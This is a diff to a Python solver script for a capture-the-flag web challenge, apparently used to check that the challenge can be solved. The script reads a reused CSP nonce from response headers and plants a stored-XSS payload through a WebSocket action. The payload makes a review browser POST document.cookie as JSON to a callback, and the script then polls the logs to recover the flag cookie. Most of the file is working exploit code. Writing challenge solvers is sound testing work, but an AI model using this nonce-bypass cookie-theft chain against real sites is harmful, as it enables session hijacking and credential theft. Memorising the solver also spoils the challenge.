@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Independent HTTP/WebSocket player for the real Cursed Stale Policy browser chain."""
+"""Independent player-side test for the original Cursed Stale Policy chain."""
 import json
 import os
 import re
@@ -30,13 +30,13 @@ def main():
     if not re.fullmatch(r"TTP\{[a-z2-7]{16}\}", EXPECTED):
         raise SystemExit("Expected per-instance Flag has an invalid format")
 
-    print("[1/6] Load the real CSP analyser and capture its response policy")
+    print("[1/6] Inspect the public CSP response")
     status, first_headers, body = get("/")
     assert status == 200 and "CSP Evaluator" in body
     first_policy = first_headers.get("Content-Security-Policy")
     assert first_policy and "script-src" in first_policy
 
-    print("[2/6] Request a second page and verify the nonce is reused")
+    print("[2/6] Compare the policy on a second page")
     status, second_headers, _ = get("/guidelines")
     assert status == 200
     assert second_headers.get("Content-Security-Policy") == first_policy
@@ -44,7 +44,7 @@ def main():
     assert nonce_match, "CSP response did not contain a nonce"
     nonce = nonce_match.group(1)
 
-    print("[3/6] Read the cached policy through the public WebSocket action")
+    print("[3/6] Connect to the public WebSocket interface")
     ws_url = BASE.replace("http://", "ws://", 1) + "/ws"
     ws = websocket.create_connection(ws_url, timeout=10)
     ws.send(json.dumps({"type": "fetch_default_csp"}))
@@ -55,41 +55,45 @@ def main():
             assert message.get("payload") == first_policy
             break
     else:
-        raise AssertionError("WebSocket did not return the cached CSP policy")
+        raise AssertionError("WebSocket did not return the default CSP policy")
 
-    print("[4/6] Submit a nonce-bearing payload to the real Bull review queue")
-    # The same-origin request carries the browser's cookie automatically.
-    # The application's callback logger records the actual request headers.
+    print("[4/6] Submit a nonce-bearing review payload")
+    # The review browser is assigned a non-HttpOnly Flag cookie. The submitted
+    # page sends its cookie string as JSON to the same-origin callback.
+    # Synchronous XHR ensures the request finishes before the bot closes its page.
     payload = (
         f'<script nonce="{nonce}">'
-        "var proof = new XMLHttpRequest();"
-        "proof.open('GET','/callback?proof=review',false);"
-        "proof.send();"
+        "var review = new XMLHttpRequest();"
+        "review.open('POST','/callback',false);"
+        "review.setRequestHeader('Content-Type','application/json');"
+        "review.send(JSON.stringify({cookies:document.cookie}));"
         "</script>"
     )
     ws.send(json.dumps({"type": "trigger_xss", "payload": payload}))
 
-    print("[5/6] Wait for target-local Puppeteer/Chromium and retrieve the callback request")
+    print("[5/6] Wait for the review browser and inspect Request History")
     deadline = time.monotonic() + 60
-    cookie_header = None
+    recovered = None
     while time.monotonic() < deadline:
         ws.send(json.dumps({"type": "fetch_logs"}))
         message = receive_json(ws, 2)
         if not message or message.get("type") != "update_logs":
             continue
         for entry in message.get("payload", []):
-            if (entry.get("args") or {}).get("proof") == "review":
-                cookie_header = (entry.get("headers") or {}).get("cookie")
-                if cookie_header:
+            data = entry.get("data")
+            if isinstance(data, dict):
+                cookies = data.get("cookies", "")
+                if isinstance(cookies, str) and "flag=" in cookies:
+                    recovered = cookies
                     break
-        if cookie_header:
+        if recovered:
             break
 
-    assert cookie_header, "No browser callback with a Cookie header was recorded"
-    assert EXPECTED in cookie_header, "The administrator browser did not disclose the exact instance Flag"
+    assert recovered, "No JSON callback containing the review browser cookie was recorded"
+    assert EXPECTED in recovered, "The callback body did not contain the exact instance Flag"
 
-    print("[6/6] Exact per-instance administrator Flag recovered through the real browser chain")
-    print("PASS: stale CSP nonce -> stored XSS -> Puppeteer Chromium -> callback log -> exact Flag")
+    print("[6/6] Exact per-instance Flag recovered through the original cookie-to-JSON path")
+    print("PASS: stale CSP nonce -> stored XSS -> cookie access -> POST callback JSON -> Request History")
     ws.close()
 
 
